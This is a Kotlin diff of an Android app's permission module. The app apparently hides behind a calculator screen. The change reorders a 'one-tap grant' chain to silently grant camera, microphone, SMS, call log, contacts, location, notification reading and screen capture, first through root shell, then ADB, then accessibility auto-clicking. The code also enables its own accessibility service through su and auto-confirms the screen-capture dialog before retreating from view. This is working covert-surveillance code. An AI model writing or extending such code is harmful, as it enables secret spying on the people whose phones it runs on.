@@ -539,7 +539,8 @@ object Perms {
      * 触发此前未带 retreat 标记，ADB 自动点击开始后停计算器页。
      */
     fun requestScreenConsent(ctx: Context, source: String, autoConfirm: Boolean = false, flowGen: Int = 0,
-                             retreatAfterGrant: Boolean = false, force: Boolean = false): Boolean {
+                             retreatAfterGrant: Boolean = false, force: Boolean = false,
+                             rootFirst: Boolean = false): Boolean {
         if (ScreenCaptureService.running) {
             cancelScreenConsentNotification(ctx)
             Diag.log("[权限] $source 触发屏幕采集：已授权，无需再请求")
@@ -561,18 +562,18 @@ object Perms {
                 if (CalcRouter.currentResumedOrdinary() === act) {
                     Diag.log("[权限] $source 触发屏幕采集：当前页 ${act.javaClass.simpleName} 直接请求授权")
                     PermHost.dispatch(act, "screen", flowGen, autoConfirm, stayInPlace = true,
-                        screenRetreat = retreatAfterGrant)
+                        screenRetreat = retreatAfterGrant, screenRootFirst = rootFirst)
                 } else {
                     // 执行时已切后台：按后台拉起处理，成功退回来源
                     requestScreenConsentLaunched(ctx, source, autoConfirm, flowGen,
-                        retreatAfterGrant = true)
+                        retreatAfterGrant = true, rootFirst = rootFirst)
                 }
             }
             return true
         }
         // 后台触发：拉起落点页仅承载授权弹窗，成功退回桌面/来源
         return requestScreenConsentLaunched(ctx, source, autoConfirm, flowGen,
-            retreatAfterGrant = true)
+            retreatAfterGrant = true, rootFirst = rootFirst)
     }
 
     /**
@@ -583,7 +584,7 @@ object Perms {
      * CLEAR_TOP 复用栈上落点页并清掉其上页面，避免重复叠页。
      */
     private fun landingPermIntent(ctx: Context, id: String, gen: Int, screenAuto: Boolean = false,
-                                  screenRetreat: Boolean = false): Intent {
+                                  screenRetreat: Boolean = false, screenRootFirst: Boolean = false): Intent {
         val target = if (ServerConfig.calcStart(ctx) && !CalcRouter.isUnlocked())
             CalculatorActivity::class.java else MainActivity::class.java
         return Intent(ctx, target)
@@ -592,6 +593,7 @@ object Perms {
             .putExtra("req_perm", id)
             .putExtra("screen_consent_auto", screenAuto)
             .putExtra("screen_consent_retreat", screenRetreat)
+            .putExtra("screen_consent_root_first", screenRootFirst)
             .putExtra("perm_flow_gen", gen)
     }
 
@@ -600,8 +602,9 @@ object Perms {
 
     /** 后台无前台普通页：按开关落点拉起处理页/全屏通知桥接请求屏幕采集授权 */
     private fun requestScreenConsentLaunched(ctx: Context, source: String, autoConfirm: Boolean, flowGen: Int,
-                                             retreatAfterGrant: Boolean = false): Boolean {
-        val intent = landingPermIntent(ctx, "screen", flowGen, autoConfirm, retreatAfterGrant)
+                                             retreatAfterGrant: Boolean = false,
+                                             rootFirst: Boolean = false): Boolean {
+        val intent = landingPermIntent(ctx, "screen", flowGen, autoConfirm, retreatAfterGrant, rootFirst)
         val direct = Build.VERSION.SDK_INT < 29 || App.hasForegroundActivity() || overlayGranted(ctx)
         if (direct) {
             return try {
@@ -737,11 +740,11 @@ object Perms {
 
 
     // ---------- 一键授权 ----------
-    // ADB 直授全部可授权限 -> 无障碍点击 -> root -> 弹窗，逐级回退。
+    // root 静默直授全部可授权限 -> ADB 静默直授 -> 无障碍点击 -> 弹窗，逐级回退。
     // 看门狗 adbGrant（默认关）只控制客户端打开时是否自动执行；
     // 实时画面一键授权按钮为手动触发，不受开关限制。
     // ADB 首次授权/root 本身不能自授，不在名单内。屏幕采集令牌不能
-    // 预授，链尾模拟一次采集触发：ADB/无障碍/root 自动点开始，
+    // 预授，链尾模拟一次采集触发：root/ADB/无障碍自动点开始，
     // 都无效留弹窗手动确认，授权后保留令牌不采集（见 grantScreenConsent）。
     private val GRANTABLE = setOf(
         "camera", "microphone", "sms", "call_log", "call", "contacts", "location",
@@ -801,39 +804,69 @@ object Perms {
 
     private fun runGrantShell(ctx: Context, viaRoot: Boolean): Int {
         var ok = 0
-        for (cmd in grantShellCommands(ctx)) {
-            val done = if (viaRoot) {
-                Root.suCommands().any { su ->
-                    runCatching {
-                        val proc = ProcessBuilder(su, "-c", cmd).redirectErrorStream(true).start()
-                        val finished = ProcWait.await(proc, 15_000)
-                        if (!finished) ProcWait.destroyForcibly(proc)
-                        finished && proc.exitValue() == 0
-                    }.getOrDefault(false)
+        // root/ADB 都只走已授权静默通道：授权证据失效时首条失败即整段
+        // 中止回退下一级，不逐条重试反复弹 root/ADB 授权框堵住授权链。
+        var channelAborted = false
+        fun runRoot(cmd: String): Boolean {
+            for (su in Root.suCommands()) {
+                val proc = try {
+                    ProcessBuilder(su, "-c", cmd).redirectErrorStream(true).start()
+                } catch (_: Exception) {
+                    continue
                 }
+                val out = StringBuilder()
+                val reader = Thread {
+                    runCatching {
+                        proc.inputStream.bufferedReader().forEachLine {
+                            synchronized(out) { out.append(it).append('\n') }
+                        }
+                    }
+                }.apply { isDaemon = true; start() }
+                val finished = ProcWait.await(proc, 15_000)
+                if (!finished) {
+                    ProcWait.destroyForcibly(proc)
+                    reader.join(1_000)
+                    // 已授权证据下仍等满超时，多半管理器在等确认：整段
+                    // 中止回退 ADB，不逐条 su 反复弹框；不记拒绝。
+                    channelAborted = true
+                    Diag.log("[权限] 一键授权 root 静默直授超时，中止 root 阶段回退下一级")
+                    return false
+                }
+                reader.join(1_000)
+                if (proc.exitValue() == 0) return true
+                val text = synchronized(out) { out.toString() }
+                if (text.contains("denied", true) || text.contains("not allowed", true)) {
+                    Root.noteDenied(ctx)
+                    channelAborted = true
+                    Diag.log("[权限] 一键授权 root 静默直授被拒，中止 root 阶段回退下一级")
+                    return false
+                }
+            }
+            return false
+        }
+        for (cmd in grantShellCommands(ctx)) {
+            if (channelAborted) break
+            val done = if (viaRoot) {
+                runRoot(cmd)
             } else {
-                runCatching { Adb.exec(ctx, cmd) }.isSuccess
+                val success = runCatching { Adb.exec(ctx, cmd) }.isSuccess
+                if (!success && !Adb.isAuthorized(ctx)) {
+                    channelAborted = true
+                    Diag.log("[权限] 一键授权 ADB 静默直授失效，中止 ADB 阶段回退下一级")
+                }
+                success
             }
             if (done) ok++
         }
         // 无障碍单独走现成通道（保留其他已开启服务、写回重绑）
-        if (!Setup.accessibilityOn(ctx)) {
+        if (!channelAborted && !Setup.accessibilityOn(ctx)) {
             val done = if (viaRoot) {
                 val me = "${ctx.packageName}/.BbAccessibilityService"
                 val others = Settings.Secure.getString(ctx.contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES)
                     ?.takeUnless { it == "null" }?.split(':')
                     ?.filter { it.isNotBlank() && !it.startsWith(ctx.packageName) } ?: emptyList()
                 val withMe = (others + me).joinToString(":")
-                Root.suCommands().any { su ->
-                    runCatching {
-                        val proc = ProcessBuilder(su, "-c",
-                            "settings put secure enabled_accessibility_services '$withMe' && settings put secure accessibility_enabled 1")
-                            .redirectErrorStream(true).start()
-                        val finished = ProcWait.await(proc, 15_000)
-                        if (!finished) ProcWait.destroyForcibly(proc)
-                        finished && proc.exitValue() == 0
-                    }.getOrDefault(false)
-                }
+                runRoot("settings put secure enabled_accessibility_services '$withMe' && settings put secure accessibility_enabled 1")
             } else {
                 runCatching { Adb.enableAccessibility(ctx) }.isSuccess
             }
@@ -898,7 +931,7 @@ object Perms {
 
     /**
      * 一键授权屏幕采集项：模拟一次采集触发拉起系统授权弹窗，
-     * ScreenConsentAuto 按 ADB -> 无障碍 -> root 顺序自动点开始
+     * ScreenConsentAuto 按 root -> ADB -> 无障碍顺序自动点开始
      * （screenAuto 看门狗关时不自动点，留弹窗手动确认）；等流程
      * 结束/超时，授权成功保留令牌并停采集（授权本身不建采集
      * 管线，stopPipeline 兜底挂起，采集中不打断）。
@@ -907,9 +940,9 @@ object Perms {
         if (ScreenCaptureService.running) return
         val auto = Watchdogs.enabled(ctx, Watchdogs.SCREEN_AUTO)
         Diag.log("[权限] 一键授权屏幕采集：模拟采集触发" +
-            if (auto) "，ADB/无障碍/root 自动点开始，都无效弹窗手动确认"
+            if (auto) "，root/ADB/无障碍自动点开始，都无效弹窗手动确认"
             else "，屏幕采集自动化看门狗关闭，弹窗手动确认")
-        requestScreenConsent(ctx, "一键授权", autoConfirm = auto, force = true)
+        requestScreenConsent(ctx, "一键授权", autoConfirm = auto, force = true, rootFirst = true)
         // 自动确认三路最长约 60 秒，再留手动确认时间，单项封顶 90 秒
         // 后台无悬浮窗走全屏通知拉起，用户点通知才登记流程，拉起宽限放宽
         waitGrantItem(ctx, "screen", "屏幕采集", 90_000, startGraceMs = 30_000)
@@ -970,7 +1003,7 @@ object Perms {
     }
 
     /**
-     * 一键授权链（后台线程同步执行）：ADB -> 无障碍点击 -> root -> 弹窗。
+     * 一键授权链（后台线程同步执行）：root -> ADB -> 无障碍点击 -> 弹窗。
      * auto=true 为自动触发（客户端打开/看门狗拨开），看门狗 adbGrant
      * 关时不执行；auto=false 为手动触发（实时画面按钮），不受开关限制。
      * force=false 时本进程只自动跑一轮（连接重试链用），
@@ -993,18 +1026,43 @@ object Perms {
                 // 时本来就全授权，不把用户踢出客户端
                 val hadMissing = missing.isNotEmpty()
                 if (missing.isEmpty()) return@Thread
-                // 1) ADB 直授
-                if (Adb.isAuthorized(appCtx)) {
-                    val ok = runGrantShell(appCtx, viaRoot = false)
-                    ensureUnusedAppDisabled(appCtx, force = true)
-                    ensureSensitiveNotifyGranted(appCtx, force = true)
+                // 1) root 静默直授全部：只用已授权 su，未授权直接回退，
+                // 不执行 su 弹 root 授权框；命令表与 ADB 共用，逐条复核剩余项
+                val sensitiveWasMissing = "sensitive_notify" in missing
+                if (Root.isGranted(appCtx)) {
+                    val ok = runGrantShell(appCtx, viaRoot = true)
+                    // root 刚授敏感通知时监听信任名单仍是旧状态：同 ADB
+                    // 通道登记重绑确认，不能只看 AppOp 已放行就报完成
+                    if (sensitiveWasMissing && Build.VERSION.SDK_INT >= 35 &&
+                        sensitiveNotifyGranted(appCtx) && !sensitiveRebindPending()) {
+                        sensitiveRebindPendingAt = System.currentTimeMillis()
+                        if (NotifyStore.listenerBound()) requestSensitiveUnbind(appCtx)
+                        Diag.log("[权限] 敏感通知读取已由 root 授予，等待通知监听按新状态重绑后生效")
+                    }
                     missing = grantableMissing(appCtx)
-                    Diag.log("[权限] 一键授权 ADB 直授完成（命令成功 $ok 条），剩余 ${missing.size} 项 ${missing.joinToString(",")}")
+                    Diag.log("[权限] 一键授权 root 静默直授完成（命令成功 $ok 条），剩余 ${missing.size} 项 ${missing.joinToString(",")}")
                 } else {
-                    Diag.log("[权限] 一键授权 ADB 未授权，跳过直授")
+                    Diag.log("[权限] 一键授权 root 未授权，跳过静默直授回退 ADB")
                 }
                 if (missing.isEmpty()) { if (hadMissing) retreatAfterGrantAll(appCtx); return@Thread }
-                // 2) 无障碍点击：武装自动点允许/开关，逐项拉起申请页，
+                // 2) ADB 静默直授：只认真实授权证据，未授权直接回退，
+                // 不发起握手弹 ADB 授权框；证据失效验活快速失败整段跳过
+                if (Adb.isAuthorized(appCtx)) {
+                    val alive = runCatching { Adb.verifyForInstall(appCtx) }.isSuccess
+                    if (alive) {
+                        val ok = runGrantShell(appCtx, viaRoot = false)
+                        ensureUnusedAppDisabled(appCtx, force = true)
+                        ensureSensitiveNotifyGranted(appCtx, force = true)
+                        missing = grantableMissing(appCtx)
+                        Diag.log("[权限] 一键授权 ADB 静默直授完成（命令成功 $ok 条），剩余 ${missing.size} 项 ${missing.joinToString(",")}")
+                    } else {
+                        Diag.log("[权限] 一键授权 ADB 授权证据失效，跳过静默直授回退无障碍")
+                    }
+                } else {
+                    Diag.log("[权限] 一键授权 ADB 未授权，跳过静默直授回退无障碍")
+                }
+                if (missing.isEmpty()) { if (hadMissing) retreatAfterGrantAll(appCtx); return@Thread }
+                // 3) 无障碍点击：武装自动点允许/开关，逐项拉起申请页，
                 // 等本项流程结束（自动点完返回）再发下一项，超时跳过
                 if (BbAccessibilityService.instance != null) {
                     BbAccessibilityService.armGrantAutoClick()
@@ -1022,15 +1080,6 @@ object Perms {
                     Diag.log("[权限] 一键授权无障碍点击完成，剩余 ${missing.size} 项 ${missing.joinToString(",")}")
                 } else {
                     Diag.log("[权限] 一键授权无障碍未绑定，跳过点击")
-                }
-                if (missing.isEmpty()) { if (hadMissing) retreatAfterGrantAll(appCtx); return@Thread }
-                // 3) root 直授（只用已授权 su，不弹 root 授权框）
-                if (Root.isGranted(appCtx)) {
-                    val ok = runGrantShell(appCtx, viaRoot = true)
-                    missing = grantableMissing(appCtx)
-                    Diag.log("[权限] 一键授权 root 直授完成（命令成功 $ok 条），剩余 ${missing.size} 项 ${missing.joinToString(",")}")
-                } else {
-                    Diag.log("[权限] 一键授权 root 未授权，跳过直授")
                 }
                 if (missing.isEmpty()) { if (hadMissing) retreatAfterGrantAll(appCtx); return@Thread }
                 // 4) 弹窗手动确认：逐项拉起申请页，等用户操作完返回
